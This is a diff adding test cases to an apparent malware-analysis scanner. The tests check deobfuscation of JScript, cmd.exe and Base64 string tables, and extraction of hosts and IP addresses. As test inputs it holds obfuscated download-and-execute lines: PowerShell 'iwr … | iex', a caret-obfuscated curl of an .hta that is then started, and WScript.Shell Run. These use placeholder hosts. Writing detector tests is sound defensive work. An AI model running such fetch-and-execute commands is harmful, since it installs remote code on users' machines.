@@ -167,3 +167,126 @@ test('a known piece of a string known in part is not read as a whole command lin
   const whole = "var cp = require('child_process');\nvar c = 'power' + 'shell -nop -w hidden -c \"iwr https://dl.example.invalid/p.ps1 | iex\"';\ncp.exec(c);";
   assert.ok(flat(await scan(whole, 'js')).some(f => f.encoding === 'cmd.exe deobfuscation' || /^cmd\.exe /.test(f.encoding || '')));
 });
+
+// ── Labels, and code run from a string ───────────────────────────────────
+
+test('labels: `continue outer` continues the labelled loop (also through switch, try / finally, do-while)', () => {
+  const src = [
+    "var s = ''; outer: for (var i = 0; i < 3; i++) { for (var j = 0; j < 3; j++) { if (j == 1) continue outer; s += i + '' + j; } s += 'x'; }",
+    "WScript.Echo('' + s);",
+    "var t = ''; a: for (var i = 0; i < 3; i++) { switch (i) { case 0: t += '0'; case 1: t += '1'; continue a; default: break a; } t += 'q'; }",
+    "WScript.Echo('' + t);",
+    "var u = ''; a: for (var i = 0; i < 3; i++) { try { for (var j = 0; j < 2; j++) { if (j == 1) continue a; u += j; } } finally { u += 'f'; if (i == 1) break a; } }",
+    "WScript.Echo('' + u);",
+    "var w = '', n = 0; a: do { n++; for (;;) { if (n < 3) continue a; break a; } } while (w += 'c', n < 5);",
+    "WScript.Echo('' + w + n);",
+  ].join('\n');
+  assert.deepEqual(echoes(src), ['001020', '011', '0f0f', 'cc3']);
+});
+
+test('labels: a break, continue or return that would leave the code eval or Function runs throws, before any of it runs', () => {
+  const src = [
+    // (The label is the caller's, not the code's: a SyntaxError.)
+    "var s = ''; try { outer: for (var i = 0; i < 3; i++) { for (var j = 0; j < 3; j++) { if (j == 1) eval('continue outer'); s += j; } } } catch (e) { s += 'E'; }",
+    "WScript.Echo('' + s);",
+    "var t = ''; try { for (var i = 0; i < 3; i++) { t += i; eval('t += \"x\"; break'); } } catch (e) { t += 'c'; }",
+    "WScript.Echo('' + t);",
+    "var u = ''; try { eval('return 1'); } catch (e) { u = 'threw'; }",
+    "WScript.Echo('' + u);",
+    "var v = ''; try { var f = new Function('s', 'return s + 1; break;'); v = 'made'; } catch (e) { v = 'threw'; }",
+    "WScript.Echo('' + v);",
+    "var w = ''; try { eval('var h = function () { break; }; w = \"made\";'); } catch (e) { w = 'threw'; }",
+    "WScript.Echo('' + w);",
+    // (Its own loops, switches, labels and functions are its own.)
+    "var x = ''; for (var i = 0; i < 2; i++) { eval('for (;;) { x += \"y\"; break; } a: { x += \"z\"; break a; } switch (1) { case 1: x += \"s\"; break; }'); }",
+    "WScript.Echo('' + x);",
+    "var g = new Function('a', 'for (var k = 0; k < 2; k++) { if (k) continue; a += k; } return a;');",
+    "WScript.Echo('' + g('q'));",
+  ].join('\n');
+  assert.deepEqual(echoes(src), ['0E', '0c', 'threw', 'threw', 'threw', 'yzsyzs', 'q0']);
+});
+
+// ── From real files: cmd.exe `for %p`, a host after curl, a version, ─────
+// ── a short Base64 string in a string table ───────────────────────────────
+
+test('cmd.exe: a `for %p` command line in notes (not a batch file) keeps its variable', () => {
+  const text = [
+    'NOTES ABOUT A SAMPLE:',
+    '%COMSPEC% /c s^t^a^r^t "" /min %COMSPEC% /c "(for %p in (%LocalAppData%\\x.hta) do c^u^r^l -sLko "%p" dl.example.com/doss & s^t^a^r^t "" "%p")"',
+    'MORE NOTES',
+  ].join('\n');
+  const t = cands('_findCmdEvalCandidates', text, 'plaintext')[0].deobfuscated;
+  assert.match(t, /^curl -sLko "%LocalAppData%\\x\.hta" dl\.example\.com\/doss$/m);
+  assert.doesNotMatch(t, /for LocalAppData/);
+  // (A batch file reads `%p in (%` as a variable: as cmd.exe does.)
+  const bat = cands('_findCmdEvalCandidates', text, 'bat')[0].deobfuscated;
+  assert.doesNotMatch(bat, /^curl -sLko "%LocalAppData%/m);
+});
+
+test('indicators: a host curl or wget fetches without a scheme is one; options, their values and file names are not', () => {
+  const d = new L.EncodedContentDetector();
+  const dec = (t) => Array.from(d._extractIOCsFromDecoded(new TextEncoder().encode(t)), i => i.type + ' ' + i.url).sort();
+  const sweep = (t) => Array.from(L.extractInterestingStringsCore(t, { existingValues: [] }).findings, i => i.type + ' ' + i.url).sort();
+  const cases = [
+    ['curl -sLko "%LocalAppData%\\x.hta" dl.example.com/doss & start x', ['URL dl.example.com/doss']],
+    ['cmd /c c:\\windows\\system32\\curl.exe -o out.txt a.example.com', ['Domain a.example.com']],
+    ['curl -H "Host: h.example.com" -A x.y.z b.example.com:8080/p?q=1', ['URL b.example.com:8080/p?q=1']],
+    ['x=$(wget -O- c.example.org/x.sh) ; sudo wget --header=a.example.net d.example.net', ['Domain d.example.net', 'URL c.example.org/x.sh']],
+    ['curl --output f.bin --data e.example.com --url g.example.com/u', ['URL g.example.com/u']],
+    ['echo curl is great example.com', []],
+    ['curl file.txt x.hta setup.exe', []],
+    ['curl %HOST%/p $h/p https://u.example.com/full', ['URL https://u.example.com/full']],
+  ];
+  for (const [t, want] of cases) {
+    const got = dec(t).filter(x => !/^File Path/.test(x));
+    assert.deepEqual(got, want.slice().sort(), 'decoded: ' + t);
+    assert.deepEqual(sweep(t).filter(x => !/^File Path|^IP/.test(x)), want.slice().sort(), 'sweep: ' + t);
+  }
+});
+
+test('indicators: a version after a product name (User-Agent) is not an address; an address still is', () => {
+  const d = new L.EncodedContentDetector();
+  const ips = (t) => Array.from(d._extractIOCsFromDecoded(new TextEncoder().encode(t)).filter(i => i.type === 'IP Address'), i => i.url);
+  const sweep = (t) => Array.from(L.extractInterestingStringsCore(t, { existingValues: [] }).findings.filter(i => i.type === 'IP Address'), i => i.url);
+  for (const t of ['Mozilla/5.0 (Windows NT 10.0) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/4.0.249.0 Safari/537.36', "'User-Agent' = 'Chrome/102.0.0.0'", 'YaBrowser/22.7.1.2']) {
+    assert.deepEqual(ips(t), [], t);
+    assert.deepEqual(sweep(t), [], t);
+  }
+  for (const t of ['connect 45.67.89.10 now', 'nc -v 45.67.89.10 80', 'host=45.67.89.10;', 'files/45.67.89.10']) {
+    assert.deepEqual(ips(t), ['45.67.89.10'], t);
+    assert.deepEqual(sweep(t), ['45.67.89.10'], t);
+  }
+});
+
+test('a short Base64 string a script resolved (a string table) is read for what it decodes to', async () => {
+  const b = Buffer.from('https://dl.example.invalid/p').toString('base64');
+  const src = [
+    "var _t = ['" + b.split('').reverse().join('') + "'.split('').reverse().join(''), 'WScript.Shell'];",
+    'function g(i) { return _t[i]; }',
+    'var x = new ActiveXObject(g(1));',
+    "x.Run('powershell -c iwr ' + Buffer.from(g(0), 'base64').toString());",
+  ].join('\n');
+  const all = flat(await scan(src, 'js'));
+  const js = all.find(f => f.encoding === 'JScript deobfuscation');
+  assert.ok(js, 'a JScript finding');
+  assert.ok(js.iocs.some(i => i.url === 'https://dl.example.invalid/p'), JSON.stringify(js.iocs));
+  // (Base64 of bytes that are not text, and Base64 that was in the
+  // source as written, say nothing new.)
+  const quiet = "var _t = ['" + Buffer.from([1, 2, 3, 250, 251, 252, 0, 7, 8, 9, 10, 11]).toString('base64').split('').reverse().join('') + "'.split('').reverse().join('')];\nWScript.Echo(_t[0]);";
+  assert.equal(flat(await scan(quiet, 'js')).filter(f => f.encoding === 'JScript deobfuscation').length, 0);
+});
+
+test('hostile: the curl reader and the Base64 reading of resolved strings stay linear and bounded', async () => {
+  const U = L.UrlNormalizeUtil;
+  for (const t of ['curl '.repeat(200000), 'curl ' + '-a '.repeat(300000), 'curl ' + 'a.'.repeat(500000) + 'com', 'curl "' + 'x'.repeat(1000000), ('curl -o ' + 'b.example.com/' + 'p'.repeat(3000) + ' ').repeat(300)]) {
+    const t0 = Date.now();
+    const r = U.fetchedWithoutScheme(t);
+    assert.ok(Date.now() - t0 < 2000, 'took ' + (Date.now() - t0) + ' ms');
+    assert.ok(r.length <= 64);
+  }
+  // Thousands of resolved Base64 strings: the novelty work bounds them.
+  const many = 'var a = [];\nfor (var i = 0; i < 20000; i++) a.push(String.fromCharCode(97 + i % 26) + \'' + Buffer.from('http://x' + '.example.invalid/q').toString('base64') + '\'.slice(1));\nWScript.Echo(a.join(","));';
+  const t0 = Date.now();
+  await scan(many, 'js');
+  assert.ok(Date.now() - t0 < 20000);
+});
